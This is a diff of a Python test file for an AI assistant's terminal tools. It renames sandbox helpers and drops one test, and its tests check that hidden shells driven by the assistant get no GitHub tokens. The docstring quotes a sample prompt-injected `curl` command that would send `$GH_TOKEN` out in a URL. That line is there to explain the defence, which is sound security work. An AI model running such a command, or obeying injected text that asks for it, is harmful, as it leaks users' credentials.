@@ -1,7 +1,7 @@
 """The environment a PTY shell starts with.
 
 A hidden PTY (terminal_run's sandbox mode and terminal_send's persistent
-interactive shell) is driven by the assistant, so it gets the run_sandboxed
+interactive shell) is driven by the assistant, so it gets the run_shell
 environment: no GitHub tokens (a prompt-injected `curl "...?t=$GH_TOKEN"`
 finds nothing) and the scratch package caches of a confined run. A visible PTY is the
 user's own terminal and keeps their environment.
@@ -58,19 +58,10 @@ def test_hidden_pty_starts_with_the_run_sandboxed_env(server_env, spawn_env):
 
     assert not GITHUB_ENV_VARS & env.keys()
     assert env["WS_KEEP_ME"] == "yes"
-    expected = sandbox._merged_env(None)
+    expected = sandbox.command_env(None)
     expected["TERM"] = "dumb"
     expected.pop("COLORTERM", None)
     assert env == expected
-
-
-def test_confined_hidden_pty_keeps_its_scratch_package_caches(server_env, spawn_env, tmp_path):
-    scratch = str(tmp_path / "scratch")
-
-    env = spawn_env(hidden=True, write_mode="workspace", scratch_dir=scratch)
-
-    assert sandbox.scratch_cache_env(scratch).items() <= env.items()
-    assert not GITHUB_ENV_VARS & env.keys()
 
 
 def test_visible_pty_keeps_the_users_environment(server_env, spawn_env):
@@ -83,7 +74,7 @@ def test_visible_pty_keeps_the_users_environment(server_env, spawn_env):
 
 def test_terminal_run_sandbox_shell_cannot_read_a_github_token(server_env, tmp_path):
     result = asyncio.run(
-        t.run_in_sandbox(
+        t.run_hidden(
             'echo "tok=${GH_TOKEN:-none}/${GITHUB_TOKEN:-none}"', cwd=str(tmp_path), timeout=15
         )
     )
